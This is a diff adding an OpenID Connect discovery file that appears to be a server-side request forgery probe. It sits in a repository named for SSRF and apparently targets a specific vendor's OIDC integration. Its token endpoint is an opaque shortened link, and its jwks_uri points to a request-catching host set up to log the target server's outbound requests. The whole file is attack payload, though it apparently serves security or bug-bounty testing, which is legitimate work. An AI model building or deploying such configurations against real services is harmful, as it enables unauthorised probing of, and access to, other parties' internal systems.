@@ -1,0 +1,24 @@
+{
+ "issuer": "https://raw.githubusercontent.com/craigew/oidc-ssrf-75087/main/v15",
+ "authorization_endpoint": "https://raw.githubusercontent.com/craigew/oidc-ssrf-75087/main/v15/authorize",
+ "token_endpoint": "https://tinyurl.com/2cc6c8ub",
+ "jwks_uri": "https://akeylessssrf75087.requestcatcher.com/jwks15",
+ "userinfo_endpoint": "https://raw.githubusercontent.com/craigew/oidc-ssrf-75087/main/v15/userinfo",
+ "response_types_supported": [
+  "id_token",
+  "code"
+ ],
+ "subject_types_supported": [
+  "public"
+ ],
+ "id_token_signing_alg_values_supported": [
+  "RS256"
+ ],
+ "scopes_supported": [
+  "openid"
+ ],
+ "claims_supported": [
+  "sub",
+  "email"
+ ]
+}
